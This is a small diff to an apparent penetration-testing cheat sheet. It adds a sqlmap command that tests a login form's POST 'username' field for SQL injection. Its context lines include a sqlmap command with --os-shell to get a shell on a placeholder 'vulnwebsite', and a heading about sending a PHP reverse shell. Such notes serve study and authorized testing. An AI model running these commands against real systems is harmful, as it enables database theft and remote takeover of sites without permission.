@@ -1425,6 +1425,10 @@ Send PHP reverse shell
 
 `sqlmap -u "http://vulnwebsite/sectionA.php?id=1" --cookie="[cookie]" -D Database -T Table --os-shell` (Get a Shell)
 
+POST
+
+`sqlmap -u http://thehost/include/login.php --data "password=letmein&username=this_is_a_real_username" -p "username" --dbms=mysql`
+
 
 # Hacking Wireless Networks
 
